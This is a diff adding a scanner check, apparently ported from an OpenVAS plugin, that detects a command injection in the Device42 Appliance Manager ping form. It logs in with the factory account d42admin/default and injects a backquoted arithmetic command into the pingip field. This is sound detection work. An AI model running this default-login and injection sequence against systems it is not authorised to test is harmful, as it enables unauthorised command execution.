@@ -1,0 +1,140 @@
+# Device42 DCIM Appliance Manager — OS command injection in the /ping/ form (pingip parameter)
+#
+# The Appliance Manager (port 4242 by default) passes the "pingip" field of its ping tool to a shell. A backquoted
+# command in the field is executed and its output is spliced into the host name that ping then reports as unknown.
+# The tool sits behind the Appliance Manager login, whose factory account is d42admin / default.
+#
+# Detection (QoD 75, intrusive: a login attempt, then one command execution on the appliance):
+#   1. GET /accounts/login/ must be the "Device42 Appliance Manager" login page with csrftoken and d42amid cookies.
+#   2. POST the factory credentials; the answer must be a 302 that issues a session cookie.
+#   3. POST /ping/ with pingip=127.0.0.1`expr A \* B` (A, B random). The product A*B is a value that appears nowhere
+#      in the request, so seeing it right after "127.0.0.1" in the reply proves that the command ran.
+#
+# Ported from OpenVAS/Greenbone NVT 2014/gb_device42_appliance_managerdefault_rce_11_14.nasl
+# (OID 1.3.6.1.4.1.25623.1.0.105124, GPL-2.0-only). Improvement over the NVT: the injected command is a computed
+# arithmetic result instead of reading /etc/passwd, so no file content is touched and an echoed request cannot match;
+# the login is done by the feed itself instead of relying on another plugin's stored session.
+uid: 7c4a9b1e-83d5-4f26-b0e7-5a21d96c3f48
+name: "Device42 Appliance Manager ping command injection"
+description: |
+  Detects the OS command injection in the ping tool of the Device42 DCIM Appliance Manager.
+
+  The test logs in to the Appliance Manager (port 4242 by default) with the factory account d42admin and its default
+  password, then sends the ping form a host field of the shape 127.0.0.1`expr A \* B` with two random numbers. A
+  vulnerable appliance runs the backquoted command and prints its result inside the "unknown host" error, so the
+  reply carries 127.0.0.1 followed by the product A*B, a value that is not part of the request. The test needs the
+  default credentials to be unchanged, is intrusive (a login attempt and one command run on the appliance) and writes
+  nothing on the target.
+category: rce
+cves: []
+cvss: 7.5
+severity: high
+confidence_base: 0.30
+tags: [device42, dcim, appliance-manager, command-injection, rce, intrusive]
+services: [http, https]
+ports: [4242]
+author: noctis
+version: "1.0.0"
+
+steps:
+  - id: mint
+    action: script
+    store_as: m
+    code: |
+      let a = rand_int(1000, 9999);
+      let b = rand_int(100, 999);
+      #{ a: a, b: b, prod: (a * b).to_string() }
+
+  - id: init-g
+    action: set_var
+    var_name: g
+    var_value: {connected: false, banner: ""}
+
+  - id: init-p
+    action: set_var
+    var_name: p
+    var_value: {connected: false, banner: ""}
+
+  - id: init-r
+    action: set_var
+    var_name: r
+    var_value: {connected: false, banner: ""}
+
+  - id: init-login
+    action: set_var
+    var_name: login
+    var_value: {ok: false, send: ""}
+
+  - id: init-png
+    action: set_var
+    var_name: png
+    var_value: {ok: false, send: ""}
+
+  - id: get-login
+    action: tcp_connect
+    port: "{{port}}"
+    send: "GET /accounts/login/ HTTP/1.0\r\nHost: {{target_host}}\r\n\r\n"
+    timeout_secs: 10
+    store_as: g
+
+  - id: build-login
+    action: script
+    store_as: login
+    code: |
+      let b = if type_of(g.banner) == "string" { g.banner } else { "" };
+      let c = eregmatch("csrftoken=([^; \r\n]+)", b);
+      let d = eregmatch("d42amid=([^; \r\n]+)", b);
+      if ereg("^HTTP/1\\.[01] 200", b) && stridx(b, "<title>Device42 Appliance Manager") >= 0 && c.len() > 1 && d.len() > 1 {
+        let data = "csrfmiddlewaretoken=" + c[1] + "&username=d42admin&password=default&next=%2F";
+        #{ ok: true, csrf: c[1], send: "POST /accounts/login/ HTTP/1.0\r\nHost: " + target_host + "\r\nCookie: csrftoken=" + c[1] + "; d42amid=" + d[1] + "\r\nReferer: " + scheme + "://" + target_host + "/accounts/login/?next=/\r\nContent-Type: application/x-www-form-urlencoded\r\nContent-Length: " + strlen(data) + "\r\n\r\n" + data }
+      } else { #{ ok: false, csrf: "", send: "" } }
+
+  - id: post-login
+    action: tcp_connect
+    port: "{{port}}"
+    condition: "login.ok"
+    send: "{{login.send}}"
+    timeout_secs: 10
+    store_as: p
+
+  - id: build-ping
+    action: script
+    store_as: png
+    code: |
+      let b = if type_of(p.banner) == "string" { p.banner } else { "" };
+      let d = eregmatch("d42amid=([^; \r\n]+)", b);
+      let c = eregmatch("csrftoken=([^; \r\n]+)", b);
+      let csrf = if c.len() > 1 { c[1] } else { login.csrf };
+      if login.ok && ereg("^HTTP/1\\.[01] 302", b) && d.len() > 1 {
+        let data = "csrfmiddlewaretoken=" + csrf + "&pingip=127.0.0.1%60expr+" + m.a + "+%5C*+" + m.b + "%60&ping=H";
+        #{ ok: true, send: "POST /ping/ HTTP/1.0\r\nHost: " + target_host + "\r\nCookie: csrftoken=" + csrf + "; d42amid=" + d[1] + "\r\nReferer: " + scheme + "://" + target_host + "/ping/\r\nContent-Type: application/x-www-form-urlencoded\r\nContent-Length: " + strlen(data) + "\r\n\r\n" + data }
+      } else { #{ ok: false, send: "" } }
+
+  - id: post-ping
+    action: tcp_connect
+    port: "{{port}}"
+    condition: "png.ok"
+    send: "{{png.send}}"
+    timeout_secs: 15
+    store_as: r
+
+  - id: decide
+    action: script
+    store_as: hit
+    code: |
+      let b = if type_of(r.banner) == "string" { r.banner } else { "" };
+      if png.ok && ereg("^HTTP/1\\.[01] 200", b) && stridx(b, "unknown host 127.0.0.1" + m.prod) >= 0 { "rce" } else { "" }
+
+  - id: report
+    action: match
+    source: hit
+    pattern: "^rce$"
+    on_match:
+      finding:
+        title: "Device42 Appliance Manager ping command injection"
+        description: "The ping tool of the Device42 Appliance Manager on port {{port}} ran a command placed in backquotes in the pingip field: after logging in with the factory account d42admin, a request with 127.0.0.1`expr {{m.a}} \\* {{m.b}}` was answered with the host 127.0.0.1{{m.prod}}, the computed product, which is not part of the request. An authenticated user can run operating system commands on the appliance."
+        remediation: "Change the password of the d42admin account, restrict the Appliance Manager (port 4242) to trusted management networks and keep the appliance off untrusted networks."
+        confidence_delta: 0.45
+        qod: 75
+        evidence: "ping form with 127.0.0.1`expr {{m.a}} \\* {{m.b}}` answered: unknown host 127.0.0.1{{m.prod}}"
+      stop: true
